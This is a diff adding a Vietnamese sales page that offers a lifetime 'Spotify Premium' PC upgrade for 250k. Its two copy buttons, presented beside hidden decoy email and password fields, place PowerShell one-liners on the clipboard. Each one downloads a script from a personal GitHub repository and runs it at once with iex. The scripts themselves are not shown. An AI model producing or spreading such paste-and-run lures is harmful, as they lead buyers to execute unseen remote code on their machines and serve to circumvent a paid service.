@@ -1,0 +1,377 @@
+<!DOCTYPE html>   <!-- https://spicetify.app/docs/getting-started -->
+<html lang="vi">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+  <meta name="theme-color" content="#191414" />
+  <meta name="apple-mobile-web-app-capable" content="yes" />
+  <title>Spotify Premium – Nâng cấp PC</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+
+  <style>
+    :root {
+      --bg: #191414;
+      --bg-2: #282828;
+      --card-bg: #1db954;
+      --card-light: #1ed760;
+      --text: #ffffff;
+      --text-muted: #b3b3b3;
+      --radius-lg: 20px;
+      --radius-full: 999px;
+      --shadow: 0 8px 24px rgba(0, 0, 0, 0.5);
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      min-height: 100vh;
+      font-family: "Poppins", -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      color: var(--text);
+      background:
+        radial-gradient(circle at 20% 50%, rgba(29, 185, 84, 0.15) 0, transparent 50%),
+        linear-gradient(135deg, #0f0f0f 0%, #191414 50%, #1a1a1a 100%);
+      background-attachment: fixed;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px 14px;
+      overflow-x: hidden;
+    }
+
+    .page {
+      position: relative;
+      width: 100%;
+      max-width: 480px;
+      margin: 0 auto;
+      z-index: 1;
+    }
+
+    .card-shell {
+      position: relative;
+      border-radius: var(--radius-lg);
+      padding: 3px;
+      background: linear-gradient(135deg, #1db954, #1ed760);
+      box-shadow: 0 0 60px rgba(29, 185, 84, 0.4);
+      overflow: hidden;
+    }
+
+    .card {
+      background: linear-gradient(135deg, #1a1a1a 0%, #191414 100%);
+      border-radius: calc(var(--radius-lg) - 3px);
+      padding: 32px 24px;
+      text-align: center;
+      overflow: hidden;
+    }
+
+    .logo {
+      width: 120px;
+      height: 120px;
+      margin: 0 auto 16px;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      animation: fadeIn 0.6s ease-out;
+    }
+
+    .logo img {
+      width: 100%;
+      height: 100%;
+      object-fit: contain;
+    }
+
+    .title {
+      font-size: 28px;
+      font-weight: 800;
+      margin-bottom: 8px;
+      background: linear-gradient(135deg, #1db954, #1ed760);
+      background-clip: text;
+      -webkit-background-clip: text;
+      color: transparent;
+      animation: fadeIn 0.6s ease-out 0.1s backwards;
+    }
+
+    .subtitle {
+      font-size: 14px;
+      color: var(--text-muted);
+      margin-bottom: 8px;
+      animation: fadeIn 0.6s ease-out 0.2s backwards;
+    }
+
+    .badge {
+      display: inline-block;
+      padding: 6px 14px;
+      border-radius: var(--radius-full);
+      background: rgba(29, 185, 84, 0.2);
+      border: 1px solid #1db954;
+      font-size: 12px;
+      font-weight: 600;
+      color: #1ed760;
+      margin-bottom: 20px;
+      animation: fadeIn 0.6s ease-out 0.3s backwards;
+    }
+
+    .price {
+      font-size: 32px;
+      font-weight: 800;
+      color: #1ed760;
+      text-shadow: 0 0 20px rgba(29, 185, 84, 0.5);
+      margin-bottom: 12px;
+      animation: fadeIn 0.6s ease-out 0.35s backwards;
+    }
+
+    @keyframes fadeIn {
+      from {
+        opacity: 0;
+        transform: translateY(8px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    .divider {
+      height: 1px;
+      background: linear-gradient(90deg, transparent, rgba(29, 185, 84, 0.3), transparent);
+      margin: 24px 0;
+      animation: fadeIn 0.6s ease-out 0.4s backwards;
+    }
+
+    .copy-section {
+      animation: fadeIn 0.6s ease-out 0.5s backwards;
+    }
+
+    .copy-label {
+      font-size: 12px;
+      font-weight: 600;
+      color: var(--text-muted);
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      margin-bottom: 8px;
+      display: block;
+    }
+
+    .copy-value {
+      display: none;
+    }
+
+    .copy-row {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 16px;
+    }
+
+    .copy-row:last-child {
+      margin-bottom: 0;
+    }
+
+    .btn {
+      flex: 1;
+      padding: 12px 16px;
+      border-radius: var(--radius-full);
+      border: none;
+      font-size: 14px;
+      font-weight: 700;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      text-decoration: none;
+      outline: none;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    .btn-copy {
+      background: linear-gradient(135deg, #1db954, #1ed760);
+      color: #000;
+      box-shadow: 0 8px 24px rgba(29, 185, 84, 0.4);
+    }
+
+    .btn-copy:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 12px 32px rgba(29, 185, 84, 0.5);
+      filter: brightness(1.1);
+    }
+
+    .btn-copy:active {
+      transform: translateY(0);
+      filter: brightness(0.95);
+    }
+
+    .btn span.icon {
+      font-size: 18px;
+    }
+
+    /* Toast */
+    .toast {
+      position: fixed;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%) scale(0.8);
+      background: linear-gradient(135deg, rgba(29, 185, 84, 0.2), rgba(30, 215, 96, 0.15));
+      backdrop-filter: blur(16px);
+      -webkit-backdrop-filter: blur(16px);
+      border-radius: 16px;
+      padding: 16px 24px;
+      font-size: 14px;
+      font-weight: 600;
+      color: #1ed760;
+      border: 1px solid rgba(29, 185, 84, 0.4);
+      box-shadow: 0 20px 50px rgba(29, 185, 84, 0.3);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      opacity: 0;
+      pointer-events: none;
+      z-index: 25;
+      transition: opacity 0.25s ease-out, transform 0.25s ease-out;
+      min-width: 200px;
+    }
+
+    .toast.show {
+      opacity: 1;
+      transform: translate(-50%, -50%) scale(1);
+    }
+
+    .toast span.icon {
+      font-size: 18px;
+    }
+
+    .footer {
+      text-align: center;
+      font-size: 11px;
+      color: var(--text-muted);
+      margin-top: 20px;
+      animation: fadeIn 0.6s ease-out 0.6s backwards;
+    }
+
+    @media (max-width: 360px) {
+      .card {
+        padding: 24px 16px;
+      }
+
+      .title {
+        font-size: 24px;
+      }
+
+      .subtitle {
+        font-size: 13px;
+      }
+
+      .copy-row {
+        flex-direction: column;
+      }
+
+      .btn {
+        width: 100%;
+      }
+    }
+  </style>
+</head>
+<body>
+  <!-- Toast -->
+  <div class="toast" id="toast">
+    <span class="icon">✓</span>
+    <span id="toastText">Đã sao chép</span>
+  </div>
+
+  <main class="page">
+    <div class="card-shell">
+      <section class="card">
+        <div class="logo">
+          <img src="spotifypngg.webp" alt="Spotify Premium Logo" />
+        </div>
+
+        <h1 class="title">Spotify Premium</h1>
+        <p class="subtitle">Nâng cấp PC trọn đời</p>
+
+        <div class="price">250k</div>
+
+        <div class="badge">
+          🎧 CAO VĂN NAM
+        </div>
+
+        <div class="divider"></div>
+
+        <div class="copy-section">
+          <span class="copy-label">Lệnh 1</span>
+          <div class="copy-value" id="emailValue">spotifypremium@example.com</div>
+          <div class="copy-row">
+            <button class="btn btn-copy" type="button" data-copy="iwr -useb https://raw.githubusercontent.com/caovannam2ka5/cli/refs/heads/main/install.ps1 | iex">
+              <span class="icon">📧</span>
+              <span>LỆNH 1</span>
+            </button>
+          </div>
+        </div>
+
+        <div class="copy-section">
+          <span class="copy-label">Lệnh 2</span>
+          <div class="copy-value" id="passwordValue">Password123@Spotify</div>
+          <div class="copy-row">
+            <button class="btn btn-copy" type="button" data-copy="iwr -useb https://raw.githubusercontent.com/caovannam2ka5/marketplace/refs/heads/main/resources/install.ps1 | iex">
+              <span class="icon">🔑</span>
+              <span>Lệnh 2</span>
+            </button>
+          </div>
+        </div>
+
+        <div class="footer">
+          💚 Bản Nâng Cấp Được CAO VĂN NAM sáng tạo @ 2025 
+        </div>
+      </section>
+    </div>
+  </main>
+
+  <script>
+    // Toast
+    const toast = document.getElementById("toast");
+    const toastText = document.getElementById("toastText");
+    let toastTimeout;
+
+    function showToast(message) {
+      if (!toast) return;
+      toastText.textContent = message || "Đã sao chép";
+      toast.classList.add("show");
+      clearTimeout(toastTimeout);
+      toastTimeout = setTimeout(() => {
+        toast.classList.remove("show");
+      }, 2000);
+    }
+
+    // Copy buttons
+    document.querySelectorAll("[data-copy]").forEach((btn) => {
+      btn.addEventListener("click", async () => {
+        const value = btn.getAttribute("data-copy") || "";
+        try {
+          if (navigator.clipboard && navigator.clipboard.writeText) {
+            await navigator.clipboard.writeText(value);
+          } else {
+            // fallback
+            const temp = document.createElement("textarea");
+            temp.value = value;
+            document.body.appendChild(temp);
+            temp.select();
+            document.execCommand("copy");
+            document.body.removeChild(temp);
+          }
+          const label = value.indexOf("@") !== -1 ? "Lệnh 1" : "Lệnh 2";
+          showToast("Đã sao chép " + label);
+        } catch (e) {
+          showToast("Không sao chép được");
+        }
+      });
+    });
+  </script>
+</body>
+</html>
